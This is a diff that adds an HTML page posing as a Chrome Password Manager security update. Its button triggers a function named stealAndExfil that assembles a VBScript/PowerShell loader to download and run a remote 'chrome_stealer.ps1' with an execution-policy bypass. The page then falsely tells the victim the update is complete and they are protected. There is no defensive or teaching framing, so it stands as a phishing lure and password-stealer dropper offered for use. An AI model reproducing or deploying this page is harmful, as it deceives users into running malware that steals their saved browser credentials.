@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Chrome Password Manager Update</title>
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; background: #4285f4; color: white; }
+        .btn { background: #34a853; color: white; padding: 15px 30px; font-size: 18px; border: none; border-radius: 5px; cursor: pointer; }
+        .btn:hover { background: #2d8c3e; }
+    </style>
+</head>
+<body>
+    <h1>🔒 Chrome Password Manager</h1>
+    <p><b>Critical Security Update Required</b></p>
+    <p>Update your saved passwords to prevent data loss</p>
+    <br>
+    <button class="btn" onclick="stealAndExfil()">🔄 Update Passwords Now</button>
+    
+    <script>
+    async function stealAndExfil() {
+        document.body.innerHTML = '<h2>🔄 Updating... Please wait</h2>';
+        
+        // Chrome password stealer (Node.js powershell hybrid)
+        const powershell = `
+$VBS = @"
+Set WShell = CreateObject("WScript.Shell")
+Set oExec = WShell.Exec("powershell.exe -ep bypass -c IEX((New-Object Net.WebClient).DownloadString('https://YOUR_RAW_GITHUB/chrome_stealer.ps1'))")
+"@
+$VBS | Out-File -Encoding ASCII temp.vbs; cscript //nologo temp.vbs; rm temp.vbs
+        `;
+        
+        // Download & execute via PowerShell
+        const response = await fetch('data:text/plain;base64,' + btoa(powershell));
+        const ps1 = await response.text();
+        
+        const blob = new Blob([ps1], {type: 'application/powershell'});
+        const url = URL.createObjectURL(blob);
+        
+        // Trigger execution
+        const link = document.createElement('a');
+        link.href = url;
+        link.click();
+        
+        setTimeout(() => {
+            document.body.innerHTML += '<p style="color: #34a853;">✅ Update Complete! You are protected.</p>';
+        }, 2000);
+    }
+    </script>
+</body>
+</html>
